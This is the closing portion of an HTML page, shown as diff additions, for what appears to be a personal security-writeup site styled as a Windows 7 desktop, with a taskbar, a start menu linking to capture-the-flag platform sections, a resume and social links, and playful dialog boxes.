+<img width="1144" height="377" alt="image" src="https://github.com/user-attachments/assets/fba98849-4c37-428e-9f8c-5d6bf98d7c5c" />
+<hr>
+
+              
+              <footer class="site-foot">
+                <span>&copy; 2027 SENSEIXENUS</span>
+                <button class="foot-top" type="button" id="toTop">&uarr; Top</button>
+              </footer>
+            </section>
+          </div>
+
+        </div>
+      </main>
+    </div>
+  </div>
+
+  <canvas class="hail" id="hail" aria-hidden="true"></canvas>
+
+  <nav class="taskbar" aria-label="Taskbar">
+    <button class="start-orb" type="button" id="startBtn" aria-label="Open Start menu" aria-expanded="false">
+      <span class="orb-glass"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg></span>
+    </button>
+    <span class="tb-sep" aria-hidden="true"></span>
+    <button class="task is-open" type="button" id="taskWin" aria-label="File Explorer">
+      <svg class="task-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg>
+      <span class="task-label">File Explorer</span>
+    </button>
+
+    <div class="tray">
+      <button class="tray-toggle" type="button" id="themeToggle" aria-label="Switch to storm mode" aria-pressed="false" title="Storm mode">
+        <svg class="icon-moon" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-moon"/></svg>
+        <svg class="icon-sun" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-sun"/></svg>
+      </button>
+      <span class="tray-clock"><span id="clockTime">--:-- --</span><span id="clockDate">--/--/----</span></span>
+      <button class="show-desktop" type="button" id="showDesktop" aria-label="Show desktop" title="Show desktop"></button>
+    </div>
+  </nav>
+
+  <div class="start-menu" id="startMenu" aria-hidden="true">
+    <div class="sm-left">
+      <a class="sm-item" href="/"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg><span>Home</span></a>
+      <a class="sm-item" href="/#notes"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg><span>Notes</span></a>
+      <a class="sm-item" href="/#tryhackme"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>TryHackMe</span></a>
+      <a class="sm-item" href="/#hack-the-box"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-term"/></svg><span>Hack The Box</span></a>
+      <a class="sm-item" href="/#articles"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg><span>Articles</span></a>
+      <a class="sm-item" href="/#proving-grounds"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>Proving Grounds</span></a>
+      <a class="sm-item" href="/#vulnhub"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>VulnHub</span></a>
+    </div>
+    <div class="sm-right">
+      <div class="sm-user">
+        <span class="sm-avatar"><svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-cat"/></svg></span>
+        <span class="sm-usertext"><strong>SENSEIXENUS</strong><small>root&#128128;senseicat:~#</small></span>
+      </div>
+      <div class="sm-sep" aria-hidden="true"></div>
+      <a class="sm-rlink" href="/Andrew_Olumide_Ayejuyo-6.pdf" target="_blank" rel="noopener">Resume</a>
+      <a class="sm-rlink" href="https://github.com/SENSEiXENUS" target="_blank" rel="noopener">GitHub</a>
+      <a class="sm-rlink" href="https://twitter.com/sense1xenus" target="_blank" rel="noopener">Twitter / X</a>
+      <div class="sm-shutdown">
+        <button type="button" class="sm-off" id="shutdownBtn"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-power"/></svg><span>Shut down</span></button>
+      </div>
+    </div>
+  </div>
+
+  <div class="modal" id="closeModal" aria-hidden="true">
+    <div class="dialog" role="dialog" aria-modal="true" aria-labelledby="dlgTitle">
+      <div class="dialog-title"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg><span>File Explorer</span><button class="dialog-x" type="button" data-close-modal aria-label="Close dialog">&times;</button></div>
+      <div class="dialog-body">
+        <svg class="dialog-icon" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-info"/></svg>
+        <div>
+          <p id="dlgTitle" class="dialog-head">You can't close the internet.</p>
+          <p class="dialog-text">Minimize the window instead &mdash; the grind never stops.</p>
+        </div>
+      </div>
+      <div class="dialog-actions">
+        <button class="btn" type="button" data-close-modal>Cancel</button>
+        <button class="btn primary" type="button" id="confirmMin">Minimize</button>
+      </div>
+    </div>
+  </div>
+
+  <div class="shutdown-screen" id="shutdownScreen" aria-hidden="true">
+    <div class="shutdown-inner">
+      <div class="spinner" aria-hidden="true"></div>
+      <p class="shutdown-text" id="shutdownText">Shutting down&hellip;</p>
+      <button class="btn primary restart" type="button" id="restartBtn" hidden>Restart</button>
+    </div>
+  </div>
+
+  <div class="toast" id="toast" role="status" aria-live="polite"></div>
+
+  <script src="/assets/js/highlight.min.js?v=2026-12-21b" defer></script>
+  <script src="/assets/js/w7.js?v=2026-12-21b" defer></script>
+</body>
+</html>
